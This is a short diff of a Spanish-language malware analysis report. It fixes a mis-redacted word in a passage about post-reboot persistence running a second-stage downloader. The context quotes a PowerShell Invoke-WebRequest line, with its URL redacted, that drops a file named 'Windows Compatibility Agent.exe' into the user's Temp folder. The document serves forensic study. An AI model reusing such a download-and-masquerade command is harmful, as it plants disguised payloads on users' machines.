@@ -36,7 +36,7 @@ Invoke-WebRequest -Uri '<URL-SENSIBLE-REDACTADA>'
 -OutFile 'C:\Users\<usuario>\AppData\Local\Temp\Windows Compatibility Agent.exe'
 ```
 
-Confirma en memoria lo observado en vivo: la persistencia post-reboot ejecuta el downloader de la segunda etapa. En el laboratorio la descarga no completó por la <password-redacted> TLS (misma limitación documentada en F22/F23).
+Confirma en memoria lo observado en vivo: la persistencia post-reboot ejecuta el downloader de la segunda etapa. En el laboratorio la descarga no completó por la barrera TLS (misma limitación documentada en F22/F23).
 
 ### 3.2 Comando de ejecución de persistencia (offset 0x143f6dc14)
 
